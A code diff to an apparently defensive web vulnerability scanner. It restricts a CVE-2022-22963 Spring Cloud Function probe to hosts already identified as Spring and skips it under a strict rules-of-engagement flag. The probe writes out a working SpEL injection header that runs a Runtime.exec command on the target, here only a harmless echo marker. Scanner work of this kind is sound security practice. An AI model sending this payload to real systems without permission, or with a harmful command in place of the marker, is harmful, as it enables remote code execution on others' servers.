@@ -81,6 +81,18 @@ def _looks_like_actuator_body(text):
   return "request" in data and "value" in data  # Jolokia envelope
 
 
+def _shows_spring(resp):
+  """True when a response names Spring (RM-166 I-276): `X-Application-Context`, the Whitelabel page, an actuator body or
+  the Spring Boot JSON error. JSESSIONID or Tomcat alone is Java, not Spring."""
+  text = str(resp.text)
+  if "Whitelabel Error Page" in text or any(str(k).lower() == "x-application-context" for k in resp.headers or {}):
+    return True
+  try:
+    data = _json.loads(text)
+  except (TypeError, ValueError):
+    return False
+  return isinstance(data, dict) and (_BOOT_ERROR_KEYS <= data.keys() or bool(_ACTUATOR_KEYS & data.keys()))
+
 
 def _traversal_evidence(url, text, needles):
   """The response excerpt behind a traversal finding.
@@ -1174,10 +1186,12 @@ class _WebInjectionMixin:
     _ACTUATOR_CVSS = {Severity.HIGH: V.SENSITIVE_DATA_EXPOSED, Severity.MEDIUM: V.INFO_DISCLOSURE_MEDIUM}
 
     catch_all = self._host_is_catch_all(base_url)
+    spring, raw = False, {}
     for path, desc in actuator_paths:
       try:
         url = base_url.rstrip("/") + path
         resp = requests.get(url, timeout=self._target_timeout(3), verify=False)
+        spring = spring or _shows_spring(resp)
         if resp.status_code == 200:
           # Validate it's actually an actuator/Spring endpoint
           ct = resp.headers.get("Content-Type", "").lower()
@@ -1207,75 +1221,80 @@ class _WebInjectionMixin:
         pass
 
     # --- 2. CVE-2022-22963: Spring Cloud Function SpEL injection ---
-    marker = "REDMESH_SPEL_9183"
-    try:
-      # First, check if /functionRouter exists at all (baseline without SpEL header)
-      baseline_resp = requests.post(
-        base_url + "/functionRouter",
-        data="test",
-        headers={"Content-Type": "application/x-www-form-urlencoded"},
-        timeout=self._target_timeout(5),
-        verify=False,
-      )
-      # Now send with SpEL header
-      resp = requests.post(
-        base_url + "/functionRouter",
-        data="test",
-        headers={
-          "Content-Type": "application/x-www-form-urlencoded",
-          "spring.cloud.function.routing-expression":
-            f'T(java.lang.Runtime).getRuntime().exec("echo {marker}")',
-        },
-        timeout=self._target_timeout(5),
-        verify=False,
-      )
-      spel_detected = False
-      confidence = "firm"
-      evidence_detail = ""
-      # Check 1: explicit SpEL error in response
-      if resp.status_code == 500 and ("SpelEvaluationException" in resp.text or
-                                       "EvaluationException" in resp.text or
-                                       "routing-expression" in resp.text):
-        spel_detected = True
-        evidence_detail = "SpEL error in response body"
-      # Check 2: marker in response (actual execution)
-      elif resp.status_code == 500 and marker in resp.text:
-        spel_detected = True
-        confidence = "certain"
-        evidence_detail = f"marker '{marker}' in response"
-      # Check 3: /functionRouter returns 500 with SpEL header but different
-      # status without it — indicates the header was processed
-      elif (resp.status_code == 500 and
-            baseline_resp.status_code != 500 and
-            baseline_resp.status_code in (200, 404)):
-        spel_detected = True
-        evidence_detail = (f"500 with SpEL header vs {baseline_resp.status_code} "
-                           "without — header was processed")
-      # Check 4: both return 500 but the endpoint exists (not a generic 404)
-      elif (resp.status_code == 500 and baseline_resp.status_code == 500):
-        # Both fail, but endpoint exists — likely Spring Cloud Function
-        # with routing that crashes on the SpEL expression
-        spel_detected = True
-        confidence = "tentative"
-        evidence_detail = "both requests return 500 — endpoint exists and processes routing"
+    # RM-166 (I-276): only on a host a GET above showed as Spring (a 500 to any POST proves nothing, and the POST may
+    # write on a file store); never under roe_strict.
+    if spring and getattr(self, "roe_strict", False):
+      raw["posts_skipped"] = "roe_strict"
+    elif spring:
+      marker = "REDMESH_SPEL_9183"
+      try:
+        # First, check if /functionRouter exists at all (baseline without SpEL header)
+        baseline_resp = requests.post(
+          base_url + "/functionRouter",
+          data="test",
+          headers={"Content-Type": "application/x-www-form-urlencoded"},
+          timeout=self._target_timeout(5),
+          verify=False,
+        )
+        # Now send with SpEL header
+        resp = requests.post(
+          base_url + "/functionRouter",
+          data="test",
+          headers={
+            "Content-Type": "application/x-www-form-urlencoded",
+            "spring.cloud.function.routing-expression":
+              f'T(java.lang.Runtime).getRuntime().exec("echo {marker}")',
+          },
+          timeout=self._target_timeout(5),
+          verify=False,
+        )
+        spel_detected = False
+        confidence = "firm"
+        evidence_detail = ""
+        # Check 1: explicit SpEL error in response
+        if resp.status_code == 500 and ("SpelEvaluationException" in resp.text or
+                                         "EvaluationException" in resp.text or
+                                         "routing-expression" in resp.text):
+          spel_detected = True
+          evidence_detail = "SpEL error in response body"
+        # Check 2: marker in response (actual execution)
+        elif resp.status_code == 500 and marker in resp.text:
+          spel_detected = True
+          confidence = "certain"
+          evidence_detail = f"marker '{marker}' in response"
+        # Check 3: /functionRouter returns 500 with SpEL header but different
+        # status without it — indicates the header was processed
+        elif (resp.status_code == 500 and
+              baseline_resp.status_code != 500 and
+              baseline_resp.status_code in (200, 404)):
+          spel_detected = True
+          evidence_detail = (f"500 with SpEL header vs {baseline_resp.status_code} "
+                             "without — header was processed")
+        # Check 4: both return 500 but the endpoint exists (not a generic 404)
+        elif (resp.status_code == 500 and baseline_resp.status_code == 500):
+          # Both fail, but endpoint exists — likely Spring Cloud Function
+          # with routing that crashes on the SpEL expression
+          spel_detected = True
+          confidence = "tentative"
+          evidence_detail = "both requests return 500 — endpoint exists and processes routing"
 
-      if spel_detected:
-        findings_list.append(Finding(
-          severity=Severity.CRITICAL,
-          title="CVE-2022-22963: Spring Cloud Function SpEL injection RCE",
-          cve=("CVE-2022-22963",),
-          **probe_cve_fields("CVE-2022-22963"),
-          description="Spring Cloud Function evaluates SpEL expressions from the "
-                      "spring.cloud.function.routing-expression header, enabling RCE.",
-          evidence=f"POST {base_url}/functionRouter with SpEL header → "
-                   f"{resp.status_code}. {evidence_detail}",
-          remediation="Upgrade Spring Cloud Function to >= 3.1.7 or >= 3.2.3.",
-          owasp_id="A03:2021",
-          cwe_id="CWE-94",
-          confidence=confidence,
-        ))
-    except Exception:
-      pass
+        if spel_detected:
+          findings_list.append(Finding(
+            severity=Severity.CRITICAL,
+            title="CVE-2022-22963: Spring Cloud Function SpEL injection RCE",
+            cve=("CVE-2022-22963",),
+            **probe_cve_fields("CVE-2022-22963"),
+            description="Spring Cloud Function evaluates SpEL expressions from the "
+                        "spring.cloud.function.routing-expression header, enabling RCE.",
+            evidence=f"POST {base_url}/functionRouter with SpEL header → "
+                     f"{resp.status_code}. {evidence_detail}",
+            remediation="Upgrade Spring Cloud Function to >= 3.1.7 or >= 3.2.3.",
+            owasp_id="A03:2021",
+            cwe_id="CWE-94",
+            confidence=confidence,
+          ))
+      except Exception:
+        pass
 
     # --- 3. Spring4Shell indicator: check if class.module access is possible ---
     # Safe detection: send parameter that would trigger Spring4Shell but
@@ -1382,7 +1401,7 @@ class _WebInjectionMixin:
     except Exception:
       pass
 
-    return probe_result(findings=findings_list)
+    return probe_result(raw_data=raw, findings=findings_list)
 
 
   # ── A04:2021 — IDOR indicators ──────────────────────────────────────
